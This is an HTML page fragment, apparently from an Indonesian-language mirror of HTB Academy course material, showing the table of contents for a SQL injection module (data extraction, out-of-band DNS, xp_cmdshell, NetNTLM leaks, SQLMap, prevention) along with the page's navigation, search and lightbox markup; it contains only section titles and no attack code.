data-toc-link="section-8-h2-2">Practice</a></li><li><a href="#section-8-h2-3" data-toc-link="section-8-h2-3">Question</a></li></ol></li><li><a href="#section-9" data-toc-link="section-9"><span class="toc-num">09</span><span>Data Extraction</span></a><ol class="toc-sub"><li><a href="#section-9-h2-1" data-toc-link="section-9-h2-1">Enumerating Database Name</a></li><li><a href="#section-9-h2-2" data-toc-link="section-9-h2-2">Enumerating Table Names</a></li><li><a href="#section-9-h2-3" data-toc-link="section-9-h2-3">Enumerating Column Names</a></li><li><a href="#section-9-h2-4" data-toc-link="section-9-h2-4">Further Enumeration</a></li></ol></li><li><a href="#section-10" data-toc-link="section-10"><span class="toc-num">10</span><span>Out-of-Band DNS</span></a><ol class="toc-sub"><li><a href="#section-10-h2-1" data-toc-link="section-10-h2-1">Theory</a></li><li><a href="#section-10-h2-2" data-toc-link="section-10-h2-2">Techniques</a></li><li><a href="#section-10-h2-3" data-toc-link="section-10-h2-3">Limitations</a></li><li><a href="#section-10-h2-4" data-toc-link="section-10-h2-4">Interact.sh</a></li><li><a href="#section-10-h2-5" data-toc-link="section-10-h2-5">Burp Collaborator</a></li><li><a href="#section-10-h2-6" data-toc-link="section-10-h2-6">Using a Custom DNS Record</a></li><li><a href="#section-10-h2-7" data-toc-link="section-10-h2-7">Practical Example</a></li></ol></li><li><a href="#section-11" data-toc-link="section-11"><span class="toc-num">11</span><span>Remote Code Execution</span></a><ol class="toc-sub"><li><a href="#section-11-h2-1" data-toc-link="section-11-h2-1">Scenario</a></li><li><a href="#section-11-h2-2" data-toc-link="section-11-h2-2">Verifying Permissions</a></li><li><a href="#section-11-h2-3" data-toc-link="section-11-h2-3">Enabling xp_cmdshell</a></li><li><a href="#section-11-h2-4" data-toc-link="section-11-h2-4">Reverse Shell</a></li></ol></li><li><a href="#section-12" data-toc-link="section-12"><span class="toc-num">12</span><span>Leaking NetNTLM Hashes</span></a><ol class="toc-sub"><li><a href="#section-12-h2-1" data-toc-link="section-12-h2-1">Capturing the Hash</a></li><li><a href="#section-12-h2-2" data-toc-link="section-12-h2-2">Extra: Cracking the Hash</a></li></ol></li><li><a href="#section-13" data-toc-link="section-13"><span class="toc-num">13</span><span>File Read</span></a><ol class="toc-sub"><li><a href="#section-13-h2-1" data-toc-link="section-13-h2-1">Theory</a></li><li><a href="#section-13-h2-2" data-toc-link="section-13-h2-2">Checking Permissions</a></li><li><a href="#section-13-h2-3" data-toc-link="section-13-h2-3">Reading via Boolean-based</a></li></ol></li><li><a href="#section-14" data-toc-link="section-14"><span class="toc-num">14</span><span>Tools of the Trade</span></a><ol class="toc-sub"><li><a href="#section-14-h2-1" data-toc-link="section-14-h2-1">SQLMap</a></li></ol></li><li><a href="#section-15" data-toc-link="section-15"><span class="toc-num">15</span><span>Preventing SQL Injection Vulnerabilities</span></a><ol class="toc-sub"><li><a href="#section-15-h2-1" data-toc-link="section-15-h2-1">Input Validation / Sanitization</a></li><li><a href="#section-15-h2-2" data-toc-link="section-15-h2-2">Parameterized Queries</a></li><li><a href="#section-15-h2-3" data-toc-link="section-15-h2-3">MSSQL-Specific Precautions</a></li></ol></li><li><a href="#section-16" data-toc-link="section-16"><span class="toc-num">16</span><span>Skills Assessment</span></a></li></ol>
+    <div class="toc-foot"><span><svg class="icon " viewBox="0 0 24 24" aria-hidden="true" focusable="false"><circle cx="12" cy="12" r="9"/><path d="M12 11v5"/><path d="M12 8h.01"/></svg> Daftar isi mengikuti posisi baca Anda.</span></div>
+  </aside>
+</div>
+
+<nav class="module-nav" aria-label="Navigasi modul">
+  <a class="module-nav-link prev" href="../attacking-wpa3-wi-fi-networks/"><span><svg class="icon " viewBox="0 0 24 24" aria-hidden="true" focusable="false"><path d="M19 12H5"/><path d="m11 18-6-6 6-6"/></svg> Sebelumnya</span><strong>Attacking WPA3 Wi-Fi Networks</strong></a>
+  <a class="module-nav-link next" href="../broken-authentication/"><span>Berikutnya <svg class="icon " viewBox="0 0 24 24" aria-hidden="true" focusable="false"><path d="M5 12h14"/><path d="m13 6 6 6-6 6"/></svg></span><strong>Broken Authentication</strong></a>
+</nav>
+    </main>
+    <footer class="site-footer">
+      <span>HTB Academy Library · arsip pembelajaran cybersecurity</span>
+      <span><svg class="icon " viewBox="0 0 24 24" aria-hidden="true" focusable="false"><path d="M6 3h12v18l-6-4-6 4z"/></svg> Bookmark disimpan di browser ini</span>
+    </footer>
+  </div>
+</div>
+
+<div class="search-modal" id="search-modal" hidden>
+  <div class="search-backdrop" data-search-close></div>
+  <div class="search-panel" role="dialog" aria-modal="true" aria-labelledby="search-title">
+    <div class="search-head">
+      <svg class="icon " viewBox="0 0 24 24" aria-hidden="true" focusable="false"><circle cx="11" cy="11" r="7"/><path d="m20 20-4-4"/></svg>
+      <input id="search-input" type="search" placeholder="Cari modul, topik, atau isi materi…" autocomplete="off" spellcheck="false" aria-label="Cari modul, topik, atau isi materi">
+      <button class="icon-btn" type="button" data-search-close aria-label="Tutup pencarian"><svg class="icon " viewBox="0 0 24 24" aria-hidden="true" focusable="false"><path d="M6 6l12 12"/><path d="M18 6 6 18"/></svg></button>
+    </div>
+    <div class="search-body" id="search-results">
+      <div class="search-hint"><span>Ketik minimal 2 karakter.</span><span><kbd>↑</kbd><kbd>↓</kbd> navigasi <kbd>Enter</kbd> buka</span></div>
+    </div>
+    <div class="search-foot">Pencarian mencakup seluruh modul dan judul bagian materi.</div>
+  </div>
+</div>
+
+<div class="lightbox" id="lightbox" hidden>
+  <div class="lightbox-backdrop" data-lightbox-close></div>
+  <figure class="lightbox-figure">
+    <button class="icon-btn lightbox-close" type="button" data-lightbox-close aria-label="Tutup gambar"><svg class="icon " viewBox="0 0 24 24" aria-hidden="true" focusable="false"><path d="M6 6l12 12"/><path d="M18 6 6 18"/></svg></button>
+    <img id="lightbox-img" alt="">
+    <figcaption><span id="lightbox-caption"></span><a id="lightbox-download" href="#" download><svg class="icon " viewBox="0 0 24 24" aria-hidden="true" focusable="false"><path d="M12 3v12"/><path d="m7 10 5 5 5-5"/><path d="M4 21h16"/></svg> Unduh gambar</a></figcaption>
+  </figure>
+</div>
+
+<script src="../../assets/js/catalog.js"></script>
+<script src="../../assets/js/app.js"></script>
+</body>
+</html>
